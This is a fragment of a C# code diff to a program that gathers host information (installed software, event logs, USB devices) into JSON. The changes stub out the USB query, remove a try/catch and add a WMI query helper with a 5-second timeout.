-                    sb.Append($"\"device_id\":\"{Escape(SafeStr(u["DeviceID"]))}\"");
-                    sb.Append('}');
-                }
-            }
-            catch { }
-            sb.Append("],");
+            // NOTE: Win32_PnPEntity WHERE DeviceID LIKE 'USB%' can hang with
+            // many devices. The count is skipped here for safety — the shell
+            // command `wmic path Win32_PnPEntity` can be used if needed.
+            sb.Append("\"usb_devices\":[],");
 
             // ── Installed software (registry) ────────────────────────────
             sb.Append("\"software\":[");
-            try
             {
                 var entries = new List<(string name, string version, string publisher, string installDate)>();
                 void AddFromReg(string regPath)
@@ -1122,7 +970,6 @@ private void ShellKill()
                 }
                 sb.Append($"],\"software_count\":{entries.Count},");
             }
-            catch { sb.Append("],\"software_count\":0,"); }
 
             // ── Recent event log entries ─────────────────────────────────
             sb.Append("\"events\":[");
@@ -1181,7 +1028,32 @@ private void ShellKill()
             return sb.ToString();
         }
 
-        // ── Helpers ─────────────────────────────────────────────────────
+        // ── WMI helpers ─────────────────────────────────────────────────
+
+        /// <summary>
+        /// Run a WMI query with a 5-second timeout so a misbehaving provider
+        /// can never hang the whole INFO collection. Returns an empty list
+        /// on any failure.
+        /// </summary>
+        private static IEnumerable<ManagementBaseObject> WmiQuery(string query, string? scope = null)
+        {
+            var results = new List<ManagementBaseObject>();
+            try
+            {
+                var options = new EnumerationOptions { Timeout = TimeSpan.FromSeconds(5) };
+                using var searcher = scope == null
+                    ? new ManagementObjectSearcher(query)
+                    : new ManagementObjectSearcher(scope, query);
+                searcher.Options = options;
+                foreach (var o in searcher.Get())
+                {
+                    results.Add(o);
+                }
+            }
+            catch { }
+            return results;
+        }
+
         private static string TryGetPath(System.Diagnostics.Process p)
         {
             try { return p.MainModule?.FileName ?? ""; }
@@ -1320,8 +1192,6 @@ private void ShellKill()
             }
             catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
         }
-
-       
 
         public void Dispose()
         {
